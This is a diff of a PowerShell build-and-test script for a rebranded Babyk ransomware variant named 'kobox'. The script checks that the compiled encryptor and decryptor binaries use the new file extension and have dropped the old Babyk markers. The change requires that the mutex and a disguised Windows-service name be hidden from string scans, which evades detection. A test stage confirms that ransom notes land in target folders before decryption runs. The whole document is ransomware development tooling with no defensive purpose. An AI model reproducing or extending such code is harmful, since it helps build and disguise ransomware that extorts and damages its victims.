@@ -92,13 +92,15 @@ if ($Stage -eq 'build') {
   }
   $wPepe  = [Text.Encoding]::Unicode.GetBytes('.kobox')
   $wBabyk = [Text.Encoding]::Unicode.GetBytes('.babyk')
-  $aMut   = [Text.Encoding]::ASCII.GetBytes('WUService_2f91ad')
+  $aMut   = [Text.Encoding]::ASCII.GetBytes((Get-Content 'C:\Ransomwares\dev\identity.txt')[0])
+  $aSvc   = [Text.Encoding]::Unicode.GetBytes((Get-Content 'C:\Ransomwares\dev\identity.txt')[1])
   $aOld   = [Text.Encoding]::ASCII.GetBytes('HaveSexWith')
   foreach ($f in @("$R\windows\builder\e_win.bin","$R\windows\builder\d_win.bin")) {
     $b = [IO.File]::ReadAllBytes($f); $n = Split-Path $f -Leaf
     if (-not (Has $b $wPepe))  { throw "$n missing .kobox" }
     if (Has $b $wBabyk)        { throw "$n still contains .babyk" }
-    if (-not (Has $b $aMut))   { throw "$n missing new mutex" }
+    if (Has $b $aMut)          { throw "$n mutex not encrypted" }
+    if (Has $b $aSvc)          { throw "$n service name not encrypted" }
     if (Has $b $aOld)          { throw "$n still contains old mutex" }
     Write-Host "  verified $n" -ForegroundColor Green
   }
@@ -168,7 +170,7 @@ foreach ($k in $man.Keys) {
 foreach ($dir in @($Target,"$Target\sub")) { if (-not (Test-Path (Join-Path $dir '!!!_KOBOX_READ_ME_!!!.txt'))) { Write-Host "HARD: no note in $dir"; $bad++ } }
 
 Write-Host '== decrypt, click OK twice ==' -ForegroundColor Yellow
-for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting("WUService_2f91ad"); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
+for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting((Get-Content 'C:\Ransomwares\dev\identity.txt')[0]); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
 Start-Sleep 2
 
 foreach ($k in $man.Keys) {
@@ -226,7 +228,7 @@ foreach ($k in $man.Keys) {
 foreach ($dir in @($Target,"$Target\sub")) { if (-not (Test-Path (Join-Path $dir '!!!_KOBOX_READ_ME_!!!.txt'))) { Write-Host "HARD: no note in $dir"; $bad++ } }
 
 Write-Host '== decrypt, click OK twice ==' -ForegroundColor Yellow
-for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting("WUService_2f91ad"); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
+for ($w=0; $w -lt 60; $w++) { try { $mm=[System.Threading.Mutex]::OpenExisting((Get-Content 'C:\Ransomwares\dev\identity.txt')[0]); $mm.Dispose(); Start-Sleep -Milliseconds 500 } catch { break } }; $pD = Start-Process -FilePath $DX -ArgumentList "-paths=$Target" -Wait -PassThru; $LASTEXITCODE = $pD.ExitCode
 Start-Sleep 2
 
 foreach ($k in $man.Keys) {
